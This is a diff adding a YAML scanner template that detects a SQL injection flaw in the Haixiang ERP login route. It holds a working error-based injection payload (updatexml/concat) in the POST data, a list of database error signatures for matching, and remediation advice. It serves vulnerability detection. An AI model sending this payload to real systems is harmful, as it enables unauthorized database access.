@@ -1,0 +1,87 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0281
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /getylist_login.do
+    Headers: 'Content-Type: application/x-www-form-urlencoded; charset=UTF-8'
+    PostData: accountname=test' and (updatexml(1,concat(0x7e,(select md5(123)),0x7e),1));--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - sqli
+  - info-leak
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 海翔ERP SQL注入漏洞
+    Description: |-
+      海翔ERP存在SQL注入漏洞，由于系统未对用户输入的内容进行过滤，攻击者可以通过/getylist_login.do路由进行SQL注入，从而获取数据库中的敏感信息。
+      注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+      应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+    Solution: 使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+    AffectedProducts: 官方未标注具体受影响版本
+  en:
+    Name: Haixiang ERP SQL Injection Vulnerability
+    Description: |-
+      Haixiang ERP has a SQL injection vulnerability; because the system does not filter user input, attackers can perform SQL injection through the /getylist_login.do route and obtain sensitive information in the database.
+      The injected payload makes the database raise an error; it is judged when the response body shows database error signatures — the error indicates the injected content reached the SQL syntax layer and the application does not suppress errors.
+      Does not hit when the application uses a unified error page or disables verbose errors (use boolean-based or time-based blind templates instead); the error signature list can be extended or trimmed according to the target database dialect.
+    Solution: Use parameterized queries/prepared statements; disable verbose database error output and return a unified error page in production.
+    AffectedProducts: The corpus does not specify exact versions (see the original References links)
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
